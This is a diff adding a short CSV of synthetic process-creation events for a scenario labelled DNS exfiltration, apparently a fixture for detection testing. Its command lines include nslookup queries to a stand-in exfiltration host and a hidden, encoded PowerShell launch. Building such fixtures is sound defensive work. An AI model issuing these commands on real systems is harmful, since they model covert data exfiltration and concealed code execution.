@@ -1,0 +1,4 @@
+event_id,timestamp_utc,host_id,user_id,process_guid,parent_process_guid,process_name,command_line,scenario_id
+p-201,2026-11-23T14:11:00Z,W03,U03,pg-w03-400,pg-w03-001,cmd.exe,cmd.exe /c nslookup stage1.bad-exfil.invalid,dev_dns_exfil
+p-202,2026-11-23T14:11:30Z,W03,U03,pg-w03-401,pg-w03-400,nslookup.exe,nslookup.exe stage1.bad-exfil.invalid,dev_dns_exfil
+p-203,2026-11-23T14:12:05Z,W03,U03,pg-w03-402,pg-w03-400,powershell.exe,powershell.exe -nop -w hidden -enc ZXhwb3J0,dev_dns_exfil
